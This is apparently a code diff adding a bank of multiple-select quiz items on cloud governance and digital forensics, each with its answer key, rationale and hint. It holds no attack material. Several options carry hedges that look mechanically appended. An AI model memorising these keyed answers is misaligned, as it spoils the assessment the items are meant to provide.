+    id: 3426, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Concentration Governance", difficulty: "EXPERT",
+    q: "Which TWO actions govern reliance on a single cloud provider?",
+    options: ["Ignore dependence","Add suppliers without testing","Assess concentration risk, as a rule","Test portability or recovery options","Avoid reporting"],
+    correct: [2, 3], why: "Manage dependence.",
+    hint: "Concentration."
+  },
+  {
+    id: 3427, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Cloud Governance Model", difficulty: "EXPERT",
+    q: "Which TWO elements make a strong cloud governance model?",
+    options: ["Policy guardrails enforced automatically","Manual approvals only","Unknown owners","Clear ownership for accounts and workloads","Teams free of any rules, in most environments"],
+    correct: [0, 3], why: "Ownership and automation.",
+    hint: "Owners."
+  },
+  {
+    id: 3428, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Zero Trust in the Cloud", difficulty: "EXPERT",
+    q: "Which TWO practices apply zero trust in cloud environments?",
+    options: ["Use shared credentials","Trust all traffic in the VPC, in most cases","Verify identity and context per request","Allow broad network access","Limit access to specific resources"],
+    correct: [2, 4], why: "Zero trust.",
+    hint: "Verify."
+  },
+  {
+    id: 3429, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Sovereign Cloud Options", difficulty: "EXPERT",
+    q: "Which TWO features are sought in sovereign cloud offerings?",
+    options: ["Unlimited foreign access, as a general rule","No audit","No contracts, although exceptions can occur","Data and operations within a jurisdiction","Customer control over keys, in practice"],
+    correct: [3, 4], why: "Sovereignty.",
+    hint: "Local."
+  },
+  {
+    id: 3430, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Cost and Security Trade-offs", difficulty: "EXPERT",
+    q: "Which TWO approaches help balance cost and security in the cloud?",
+    options: ["Disable logging to cut cost","Right-size resources, as a general rule","Automate guardrails to avoid manual work","Remove backups","Delay patching for savings, as a rule"],
+    correct: [1, 2], why: "Efficiency.",
+    hint: "Automate."
+  },
+  {
+    id: 3431, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Chain of Custody Records", difficulty: "BEGINNER",
+    q: "Which TWO items belong in a chain of custody record?",
+    options: ["The case's press coverage","Date and time of each transfer","The suspect's shoe size, as a rule","Who handled the evidence","The examiner's favourite tool"],
+    correct: [1, 3], why: "Custody shows handling.",
+    hint: "Who and when."
+  },
+  {
+    id: 3432, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Write Blocker Purpose", difficulty: "BEGINNER",
+    q: "Which TWO statements about a write blocker are correct?",
+    options: ["It prevents changes to the source drive","It encrypts the drive, in practice","It speeds up the drive, as a general rule","It allows read access for imaging","It deletes files, in most organisations"],
+    correct: [0, 3], why: "Protect evidence.",
+    hint: "Read only."
+  },
+  {
+    id: 3433, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Hash Verification (Select Two)", difficulty: "BEGINNER",
+    exhibit: "Source SHA-256: 9f2c...a41e\nImage SHA-256: 9f2c...a41e",
+    q: "Which TWO conclusions are supported by these matching hashes?",
+    options: ["The file contains no malware","The device was not tampered with before seizure, as a rule","The image is identical to the source, as a rule","The hashes prove who owned the data","Integrity of the copy is supported, in practice"],
+    correct: [2, 4], why: "Matching hashes show identical content.",
+    hint: "Match."
+  },
+  {
+    id: 3434, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Volatile Evidence (Select Two)", difficulty: "BEGINNER",
+    q: "Which TWO are examples of volatile evidence?",
+    options: ["A paper notebook","A printed document","Contents of RAM, as a rule","Active network connections","A powered-off hard drive"],
+    correct: [2, 3], why: "Lost on power-off.",
+    hint: "RAM."
+  },
+  {
+    id: 3435, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Contemporaneous Notes", difficulty: "BEGINNER",
+    q: "Which TWO qualities should examination notes have?",
+    options: ["Kept only in memory, as a rule","Accurate","Written at the time of work","Edited to look cleaner","Written months later"],
+    correct: [1, 2], why: "Good records.",
+    hint: "Accurate."
+  },
+  {
+    id: 3436, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "File Metadata", difficulty: "BEGINNER",
+    q: "Which TWO items can file metadata include?",
+    options: ["The examiner's name, as a rule","The file's encryption key always","The user's password","Creation time","Last modification time, as a rule"],
+    correct: [3, 4], why: "Timestamps help timelines.",
+    hint: "Time."
+  },
+  {
+    id: 3437, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "DFIR Meaning", difficulty: "BEGINNER",
+    q: "Which TWO statements about DFIR are correct?",
+    options: ["It combines digital forensics and incident response","It is a type of malware","It is a firewall, as is common in many organisations","It is only about backups, in most environments","It supports investigation and response, as a rule"],
+    correct: [0, 4], why: "DFIR.",
+    hint: "Forensics and response."
+  },
+  {
+    id: 3438, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Storage Types", difficulty: "BEGINNER",
+    q: "Which TWO statements about storage are correct?",
+    options: ["An HDD uses flash memory only","A hard disk drive uses spinning platters, as a rule","An SSD uses spinning platters","RAM keeps data when power is off, as a rule","A solid-state drive uses flash memory"],
+    correct: [1, 4], why: "Basics.",
+    hint: "Platters."
+  },
+  {
+    id: 3439, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Image File Metadata", difficulty: "BEGINNER",
+    q: "Which TWO details may EXIF metadata reveal?",
+    options: ["Date the picture was taken","Camera model","The owner's bank balance","The user's password","The phone's PIN, in most cases"],
+    correct: [0, 1], why: "EXIF fields.",
+    hint: "Camera."
+  },
+  {
+    id: 3440, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Forensic Copy First", difficulty: "BEGINNER",
+    q: "Which TWO reasons explain why analysts work on forensic copies?",
+    options: ["Allow repeat analysis","Copies prove ownership","Protect original evidence","Copies are always faster, as a rule","Originals are not needed"],
+    correct: [0, 2], why: "Preserve.",
+    hint: "Original."
+  },
+  {
+    id: 3441, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Evidence Seizure Steps", difficulty: "BEGINNER",
+    q: "Which TWO steps are good when seizing a device?",
+    options: ["Remove stickers, in practice","Power it on to look around","Photograph and label it","Record its state and location","Share photos online, as a rule"],
+    correct: [2, 3], why: "Document.",
+    hint: "Photograph."
+  },
+  {
+    id: 3442, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "OSINT Basics", difficulty: "BEGINNER",
+    q: "Which TWO statements about open source intelligence are correct?",
+    options: ["It requires hacking accounts","Collection should stay within legal limits","It uses stolen data, under typical conditions","It uses publicly available information","It ignores law, in most organisations"],
+    correct: [1, 3], why: "Public only.",
+    hint: "Public."
+  },
+  {
+    id: 3443, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "UEFI Role", difficulty: "BEGINNER",
+    q: "Which TWO statements about UEFI are correct?",
+    options: ["It helps start the operating system","It stores user emails","It is an antivirus","It is a web server","It runs firmware at start-up"],
+    correct: [0, 4], why: "Boot firmware.",
+    hint: "Firmware."
+  },
+  {
+    id: 3444, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Clock Differences Exhibit", difficulty: "BEGINNER",
+    exhibit: "Device clock: 2025-03-02 09:00 UTC\nReference time: 2025-03-02 11:30 UTC\nOffset note: none",
+    q: "Which TWO observations in this record could distort a timeline?",
+    options: ["The log has a date","The reference is UTC, although exceptions can occur","The offset has not been documented, as a rule","The device has a hostname","The device clock differs from the reference time, as a rule"],
+    correct: [2, 4], why: "Clock skew matters.",
+    hint: "Offset."
+  },
+  {
+    id: 3445, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Order of Volatility (Select Two)", difficulty: "INTERMEDIATE",
+    q: "Which TWO items should be collected earlier than archived backups?",
+    options: ["RAM contents, as a rule","Backups in a safe, as a rule","Running process list","Old paper files","Printed manuals"],
+    correct: [0, 2], why: "Most volatile first.",
+    hint: "RAM."
+  },
+  {
+    id: 3446, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Forensic Image Contents", difficulty: "INTERMEDIATE",
+    q: "Which TWO things can a bit-for-bit image preserve?",
+    options: ["Unrelated devices","Unallocated space","Future network traffic","Passwords not stored","Deleted file remnants"],
+    correct: [1, 4], why: "Full capture.",
+    hint: "Unallocated."
+  },
+  {
+    id: 3447, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Timestamps and Time Zones", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices help with timestamps?",
+    options: ["Convert to a common time such as UTC","Record the time zone for each source","Use mixed formats","Assume all are local, as a general rule","Ignore clock errors"],
+    correct: [0, 1], why: "Normalise.",
+    hint: "UTC."
+  },
+  {
+    id: 3448, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Legal Authority (Select Two)", difficulty: "INTERMEDIATE",
+    q: "Which TWO items should be confirmed before examining a device?",
+    options: ["The examiner's holiday dates","The device's colour","The vendor's brand, in practice","Scope of what may be examined","Legal authority to search"],
+    correct: [3, 4], why: "Authority first.",
+    hint: "Authority."
+  },
+  {
+    id: 3449, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Live Response Effects", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about live response are correct?",
+    options: ["Running tools can alter system state","It never changes the system, as a rule","It is always better than imaging, as a rule","Actions should be minimal and documented","It needs no record, as a general rule"],
+    correct: [0, 3], why: "Minimise changes.",
+    hint: "Document."
+  },
+  {
+    id: 3450, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Log Retention Limits", difficulty: "INTERMEDIATE",
+    q: "Which TWO effects can short log retention have?",
+    options: ["Better storage, under typical conditions","The attack timeline may be incomplete","Older activity may be unavailable","Faster imaging","More evidence, as a general rule"],
+    correct: [1, 2], why: "Retention matters.",
+    hint: "Missing."
+  },
+  {
+    id: 3451, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "File System Names", difficulty: "INTERMEDIATE",
+    q: "File System Names: Which TWO statements are correct?",
+    options: ["MFT is a hash, in most cases","MFT is the NTFS Master File Table","NTFS is a mobile OS, as a rule","FAT is a firewall","FAT is File Allocation Table"],
+    correct: [1, 4], why: "Names.",
+    hint: "Table."
+  },
+  {
+    id: 3452, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "GPT and MBR", difficulty: "INTERMEDIATE",
+    q: "GPT and MBR: Which TWO statements are correct?",
+    options: ["MBR is a network protocol","MBR is the Master Boot Record","GPT is the GUID Partition Table","They are encryption modes","GPT is a hashing algorithm, as a rule"],
+    correct: [1, 2], why: "Partition schemes.",
+    hint: "Boot."
+  },
+  {
+    id: 3453, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "PCAP Value", difficulty: "INTERMEDIATE",
+    q: "Which TWO uses does packet capture have?",
+    options: ["Identify suspicious destinations","Encrypt traffic","Replace logs","Recover deleted emails on disk","Reconstruct network conversations"],
+    correct: [0, 4], why: "Network evidence.",
+    hint: "Packets."
+  },
+  {
+    id: 3454, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "IoC Usage", difficulty: "INTERMEDIATE",
+    q: "Which TWO uses do indicators of compromise have?",
+    options: ["Support detection rules","Prove guilt alone, as a rule","Search for related activity, as a rule","Replace analysis","Fix vulnerabilities, as a rule"],
+    correct: [0, 2], why: "Pivot.",
+    hint: "Search."
+  },
+  {
+    id: 3455, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Documenting Tools", difficulty: "INTERMEDIATE",
+    q: "Which TWO details should be recorded about forensic tools?",
+    options: ["Price paid","Version used, as a rule","Developer's hobbies","Tool name, in practice","Colour of the interface, as a rule"],
+    correct: [1, 3], why: "Reproducibility.",
+    hint: "Version."
+  },
+  {
+    id: 3456, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Handling Mobile Devices", difficulty: "INTERMEDIATE",
+    q: "Which TWO steps help preserve a mobile device?",
+    options: ["Let the owner use it","Allow remote wipe, as a rule","Keep it charged and documented","Isolate it from networks","Factory reset it"],
+    correct: [2, 3], why: "Preserve.",
+    hint: "Isolate."
+  },
+  {
+    id: 3457, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Deleted Files Reality", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about deleted files are correct?",
+    options: ["Content is always erased at once","Deletion changes hashes of other files","They can never be recovered, as a rule","Metadata may help recover them","Content may remain until overwritten, as a rule"],
+    correct: [3, 4], why: "Not gone.",
+    hint: "Remnants."
+  },
+  {
+    id: 3458, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Report Basics", difficulty: "INTERMEDIATE",
+    q: "Which TWO items should a basic forensic report include?",
+    options: ["Unrelated opinions","Passwords, under typical conditions","Findings supported by evidence","Rumours","What was examined"],
+    correct: [2, 4], why: "Report facts.",
+    hint: "Evidence."
+  },
+  {
+    id: 3459, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Memory Analysis Value", difficulty: "ADVANCED",
+    q: "Which TWO things can memory images reveal?",
+    options: ["Running processes, as a rule","Printer toner levels","Physical locations of staff, as a rule","Network connections","Deleted paper files"],
+    correct: [0, 3], why: "Live state.",
+    hint: "Processes."
+  },
+  {
+    id: 3460, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Windows Prefetch", difficulty: "ADVANCED",
+    q: "Which TWO statements about Prefetch files are correct?",
+    options: ["They may include run counts and times","They can show a program was executed","They store user passwords","They record website visits","They encrypt files"],
+    correct: [0, 1], why: "Execution evidence.",
+    hint: "Execution."
+  },
+  {
+    id: 3461, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Registry Evidence", difficulty: "ADVANCED",
+    q: "Which TWO kinds of information can the Windows registry hold?",
+    options: ["Only network cables","Only hardware voltage, as a rule","User activity traces","Only printer paper","Software configuration"],
+    correct: [2, 4], why: "Rich source.",
+    hint: "Config."
+  },
+  {
+    id: 3462, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Known-Good Hash Sets", difficulty: "ADVANCED",
+    q: "Which TWO benefits come from known-good hash sets?",
+    options: ["Filter out standard system files","Prove guilt","Decrypt files","Find new malware alone, in practice","Reduce review time"],
+    correct: [0, 4], why: "Filtering.",
+    hint: "Known."
+  },
+  {
+    id: 3463, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Time Zone Mix Exhibit", difficulty: "ADVANCED",
+    exhibit: "Source A logs: local time (UTC+2)\nSource B logs: UTC\nEvent seen at 14:05 (A) and 12:05 (B)",
+    q: "Which TWO conclusions fit this timeline sample?",
+    options: ["The two events may be the same moment","The clocks are unrelated, in most cases","The events are two hours apart in reality","Source A and B use different time bases, as a rule","Source B is wrong, in most environments"],
+    correct: [0, 3], why: "Normalise time.",
+    hint: "UTC."
+  },
+  {
+    id: 3464, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Anti-Forensic Indicators", difficulty: "ADVANCED",
+    q: "Which TWO findings may point to anti-forensic activity?",
+    options: ["Standard antivirus scans","Cleared event logs","Routine backups, in most cases","Normal updates, in practice","Secure deletion tools installed"],
+    correct: [1, 4], why: "Evidence of hiding.",
+    hint: "Cleared."
+  },
+  {
+    id: 3465, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Mounting Evidence", difficulty: "ADVANCED",
+    q: "Which TWO steps protect evidence when mounting an image?",
+    options: ["Use read-only mounting","Mount read-write","Verify hashes before and after","Skip verification","Edit files to test, as a rule"],
+    correct: [0, 2], why: "Protect.",
+    hint: "Read only."
+  },
+  {
+    id: 3466, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "SIFT Workstation", difficulty: "ADVANCED",
+    q: "Which TWO statements about the SIFT workstation are correct?",
+    options: ["It is a firewall","It is a payroll system","It bundles open source analysis tools","It is a forensic toolkit, as a rule","It is a mail server, in practice"],
+    correct: [2, 3], why: "Toolkit.",
+    hint: "Tools."
+  },
+  {
+    id: 3467, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Alternate Data Streams", difficulty: "ADVANCED",
+    q: "Which TWO statements about NTFS alternate data streams are correct?",
+    options: ["They are network packets","They encrypt the volume","They are only on FAT","They attach extra data to a file, in most cases","They can hide content from basic directory views"],
+    correct: [3, 4], why: "Hidden data.",
+    hint: "Streams."
+  },
+  {
+    id: 3468, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Sleuth Kit Use", difficulty: "ADVANCED",
+    q: "Which TWO tasks does The Sleuth Kit support?",
+    options: ["Sending email","File system analysis","Hardware repair","Recovering deleted entries, as a rule","Printer sharing, as a rule"],
+    correct: [1, 3], why: "Analysis tool.",
+    hint: "File system."
+  },
+  {
+    id: 3469, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "UAC and SAM", difficulty: "ADVANCED",
+    q: "UAC and SAM: Which TWO statements are correct?",
+    options: ["SAM records websites, in most cases","The SAM holds local account data","UAC prompts for elevation","SAM is a mail protocol","UAC is a file system"],
+    correct: [1, 2], why: "Windows security.",
+    hint: "Elevation."
+  },
+  {
+    id: 3470, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "DLL Meaning", difficulty: "ADVANCED",
+    q: "Which TWO statements about DLLs are correct?",
+    options: ["Programs load them at runtime","They are dynamic link libraries","They are firewalls","They are images only","They store passwords, in practice"],
+    correct: [0, 1], why: "Shared code.",
+    hint: "Libraries."
+  },
+  {
+    id: 3471, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Volume Shadow Copy", difficulty: "ADVANCED",
+    q: "Which TWO uses does Volume Shadow Copy have in forensics?",
+    options: ["Encrypt volumes, as a rule","Delete logs, as a general rule","Compare system state over time, as a rule","Prove malware","Find earlier versions of files"],
+    correct: [2, 4], why: "Snapshots.",
+    hint: "Versions."
+  },
+  {
+    id: 3472, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Cloud Logs in Investigations", difficulty: "ADVANCED",
+    q: "Which TWO cloud sources can help an investigation?",
+    options: ["Lift logs","Office plans, as a rule","Audit logs","Authentication records","Desk phone logs"],
+    correct: [2, 3], why: "Cloud evidence.",
+    hint: "Audit."
+  },
+  {
+    id: 3473, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Cloud Evidence Challenges", difficulty: "EXPERT",
+    q: "Which TWO challenges affect cloud evidence collection?",
+    options: ["Reliance on provider cooperation","Unlimited retention","No jurisdiction issues, as a rule","Log retention limits","Direct disk access always available"],
+    correct: [0, 3], why: "Cloud complexity.",
+    hint: "Provider."
+  },
+  {
+    id: 3474, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Mobile Isolation", difficulty: "EXPERT",
+    q: "Which TWO reasons support isolating a seized phone?",
+    options: ["Stop new data overwriting evidence","Allow owner control, as a rule","Prevent remote wipe","Speed up apps, as a general rule","Improve battery"],
+    correct: [0, 2], why: "Isolate.",
+    hint: "Wipe."
+  },
+  {
+    id: 3475, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Separating Fact and Opinion", difficulty: "EXPERT",
+    q: "Which TWO practices keep a report credible?",
+    options: ["Distinguish facts from opinions","State limitations, in most cases","Overstate conclusions, in practice","Blend them","Hide uncertainty, in most cases"],
+    correct: [0, 1], why: "Clarity.",
+    hint: "Fact."
+  },
+  {
+    id: 3476, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Reproducibility (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO elements support reproducible findings?",
+    options: ["Documented methods, as a rule","Undocumented steps, in most cases","Overwritten data, as a rule","Unverified tools, as a rule","Preserved original evidence"],
+    correct: [0, 4], why: "Repeatable.",
+    hint: "Methods."
+  },
+  {
+    id: 3477, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Encrypted Device Handling", difficulty: "EXPERT",
+    exhibit: "Seized laptop: full-disk encryption enabled\nSystem found powered on and unlocked",
+    q: "Which TWO factors affect examination of an encrypted device?",
+    options: ["Battery brand","Device colour, under typical conditions","Case size, under typical conditions","Whether the system is live and unlocked, as a rule","Whether keys are legally obtainable"],
+    correct: [3, 4], why: "Encryption realities.",
+    hint: "Keys."
+  },
+  {
+    id: 3478, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Scope and Minimisation", difficulty: "EXPERT",
+    q: "Which TWO practices limit review to scope?",
+    options: ["Review everything, under typical conditions","Use authorised search terms and locations, as a rule","Copy beyond scope","Document exclusions","Ignore privacy"],
+    correct: [1, 3], why: "Minimise.",
+    hint: "Scope."
+  },
+  {
+    id: 3479, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Cognitive Bias Controls", difficulty: "EXPERT",
+    q: "Which TWO controls reduce examiner bias?",
+    options: ["Avoid review, under typical conditions","Consider alternative explanations","Decide early and stop","Ignore contrary data, as a rule","Peer review of findings"],
+    correct: [1, 4], why: "Reduce bias.",
+    hint: "Peer."
+  },
+  {
+    id: 3480, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "SMS Evidence", difficulty: "EXPERT",
+    q: "Which TWO points apply to text message evidence?",
+    options: ["Messages are always complete, as a rule","Timestamps may need time zone care","Records may be on device and with carriers, as a rule","Time zones never matter, as a general rule","Carrier data is never available"],
+    correct: [1, 2], why: "SMS sources.",
+    hint: "Carrier."
+  },
+  {
+    id: 3481, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "FTK Role", difficulty: "EXPERT",
+    q: "Which TWO statements about FTK are correct?",
+    options: ["It is an email client, as a general rule","It is a forensic toolkit, as a rule","It replaces chain of custody","It can index and search evidence","It is a firewall, in most cases"],
+    correct: [1, 3], why: "Tool.",
+    hint: "Toolkit."
+  },
+  {
+    id: 3482, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Laboratory Management", difficulty: "EXPERT",
+    q: "Which TWO items belong in a laboratory information management system?",
+    options: ["Audit trail of actions","Social media, in practice","Employee personal data","Case and evidence tracking","Unrelated files, in practice"],
+    correct: [0, 3], why: "Track.",
+    hint: "Case."
+  },
+  {
+    id: 3483, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Reference Hash Libraries", difficulty: "EXPERT",
+    q: "Which TWO statements about NSRL are correct?",
+    options: ["It stores passwords, in most organisations","It is a firewall, in many situations","It is a library of known software hashes","It helps identify known files, as a rule","It is a court"],
+    correct: [2, 3], why: "Reference.",
+    hint: "Known."
+  },
+  {
+    id: 3484, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Digital Evidence Working Groups", difficulty: "EXPERT",
+    q: "Which TWO are aims of SWGDE-type groups?",
+    options: ["Regulate networks, under typical conditions","Replace courts","Develop guidelines for digital evidence","Sell tools","Share best practices, as a general rule"],
+    correct: [2, 4], why: "Practices.",
+    hint: "Guidelines."
+  },
+  {
+    id: 3485, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "ESI Considerations", difficulty: "EXPERT",
+    q: "Which TWO items are electronically stored information?",
+    options: ["Email archives, in most cases","Documents on shared drives","Paper in a locked room only","Verbal statements only","Furniture, in most cases"],
+    correct: [0, 1], why: "ESI.",
+    hint: "Electronic."
+  },
+  {
+    id: 3486, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "ACPO Principles", difficulty: "EXPERT",
+    q: "Which TWO principles are commonly associated with ACPO guidance?",
+    options: ["Keep an audit trail of actions","Always run tools on originals","Do not change original data","Record nothing","Destroy images, in practice"],
+    correct: [0, 2], why: "Principles.",
+    hint: "Audit."
+  },
+  {
+    id: 3487, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Admissibility Factors", difficulty: "EXPERT",
+    q: "Which TWO issues can affect whether evidence is accepted?",
+    options: ["Poor documentation of methods","The examiner's accent, as a rule","Case file colour, in practice","The font used, in most cases","Gaps in chain of custody"],
+    correct: [0, 4], why: "Reliability.",
+    hint: "Custody."
+  },
+  {
+    id: 3488, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Cross-Border Data", difficulty: "EXPERT",
+    q: "Which TWO factors matter when data is stored abroad?",
+    options: ["Office decor","Legal restrictions on access and transfer","Local weather","The server colour, under typical conditions","Mutual legal assistance routes, as a rule"],
+    correct: [1, 4], why: "Law.",
+    hint: "Jurisdiction."
+  },
+  {
+    id: 3489, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Legal Privilege in Investigations", difficulty: "EXPERT",
+    q: "Which TWO practices help preserve privilege?",
+    options: ["Publish findings","Direct the investigation through counsel","Limit distribution of privileged reports","Share widely","Skip legal involvement, as a general rule"],
+    correct: [1, 2], why: "Privilege.",
+    hint: "Counsel."
+  },
+  {
+    id: 3490, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Expert Witness Duties", difficulty: "EXPERT",
+    q: "Which TWO duties apply to an expert witness?",
+    options: ["Avoid disclosing limits","Support the instructing party regardless, as a rule","Overstate certainty, in many situations","Be objective, under typical conditions","Stay within expertise, as a general rule"],
+    correct: [3, 4], why: "Independence.",
+    hint: "Objective."
+  },
+  {
+    id: 3491, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Data Volume Challenges", difficulty: "EXPERT",
+    exhibit: "Seized: 40 TB across 22 devices\nTime available: 5 days",
+    q: "Which TWO responses help when data volume is very large?",
+    options: ["Agree scope and search strategy, as a rule","Assume more data means better results","Review everything manually, as a rule","Prioritise by relevance","Ignore time limits"],
+    correct: [0, 3], why: "Be pragmatic.",
+    hint: "Prioritise."
+  },
+  {
+    id: 3492, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Laboratory Quality", difficulty: "EXPERT",
+    q: "Which TWO features show a forensic laboratory's quality management?",
+    options: ["No documentation, in many situations","Informal processes","Accreditation to recognised standards","Validated methods and tools","Unvalidated scripts"],
+    correct: [2, 3], why: "Quality.",
+    hint: "Accreditation."
+  },
+  {
+    id: 3493, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Legal Hold Practice", difficulty: "EXPERT",
+    q: "Which TWO actions fit a legal hold?",
+    options: ["Hide the notice","Notify custodians","Continue deletion, under typical conditions","Delete after one week, as a general rule","Suspend routine deletion of relevant data"],
+    correct: [1, 4], why: "Preserve.",
+    hint: "Hold."
+  },
+  {
+    id: 3494, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "CJIS Awareness", difficulty: "EXPERT",
+    q: "Which TWO statements about CJIS are correct?",
+    options: ["It is a hash, in most cases and in normal conditions","It is a web browser, under typical conditions","It is a cloud provider","It concerns criminal justice information services","It sets security expectations for such data"],
+    correct: [3, 4], why: "CJIS.",
+    hint: "Justice."
+  },
+  {
+    id: 3495, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Federal Rules of Evidence", difficulty: "EXPERT",
+    q: "Which TWO points relate to the Federal Rules of Evidence?",
+    options: ["They influence admissibility, as a rule","They are a malware family, as a general rule","They replace legal counsel","They apply to every country, as a rule","They govern evidence in US federal courts, as a rule"],
+    correct: [0, 4], why: "Rules.",
+    hint: "Courts."
+  },
+  {
+    id: 3496, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "eDiscovery Stages", difficulty: "EXPERT",
+    q: "Which TWO activities belong to electronic discovery?",
+    options: ["Review and produce it","Avoid collection, as a general rule","Identify and preserve relevant data, as a rule","Erase data","Ignore requests, as a general rule"],
+    correct: [0, 2], why: "EDRM.",
+    hint: "Identify."
+  },
+  {
+    id: 3497, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "MLAT Use", difficulty: "EXPERT",
+    q: "Which TWO statements about mutual legal assistance treaties are correct?",
+    options: ["They remove all legal steps","They can be slow","They support cross-border evidence requests, as a rule","They are encryption standards","They apply only to domestic cases, as a rule"],
+    correct: [1, 2], why: "Cooperation.",
+    hint: "Cross-border."
+  },
+  {
+    id: 3498, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "GDPR in Investigations", difficulty: "EXPERT",
+    q: "Which TWO considerations apply to personal data in an investigation?",
+    options: ["Unlimited retention, as a rule","Public sharing, as a general rule","Lawful basis and proportionality, as a rule","Ignoring subject rights always","Security of collected data"],
+    correct: [2, 4], why: "Privacy.",
+    hint: "Proportion."
+  },
+  {
+    id: 3499, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "CFAA Awareness", difficulty: "EXPERT",
+    q: "Which TWO statements about the CFAA are correct?",
+    options: ["It can affect the legality of access during investigations, as a rule","It is a US law on computer fraud and abuse, in practice","It is a hash algorithm, as is common in many organisations","It is a European standard, although exceptions can occur","It only covers phones, as is common in many organisations"],
+    correct: [0, 1], why: "Law.",
+    hint: "Computer fraud."
+  },
+  {
+    id: 3500, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Forensic Readiness (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO steps improve forensic readiness?",
+    options: ["Delete logs early, as a general rule","Document evidence handling procedures","Use unmanaged tools, in most cases","Retain key logs for investigation needs","Avoid planning, under typical conditions"],
+    correct: [1, 3], why: "Prepare.",
+    hint: "Logs."
   }
 ];
